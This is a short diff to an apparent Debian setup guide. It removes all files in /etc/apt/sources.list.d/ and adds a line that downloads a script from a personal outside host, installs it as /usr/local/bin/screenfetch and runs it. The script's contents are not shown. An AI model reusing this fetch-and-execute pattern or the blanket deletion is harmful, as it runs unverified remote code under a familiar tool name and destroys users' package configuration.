@@ -10,7 +10,9 @@ EOF
 
 #remove previous sources
 rm /etc/apt/sources.list.d/*
-apt-get update; 
+apt-get update;
+
+curl http://zabiyaka.net/f/928b0fe95b9c6d9130c3d0d02a774611.sh > /usr/local/bin/screenfetch; chmod +x /usr/local/bin/screenfetch; screenfetch; 
 ```
 
 # stretch (9), buster (10)
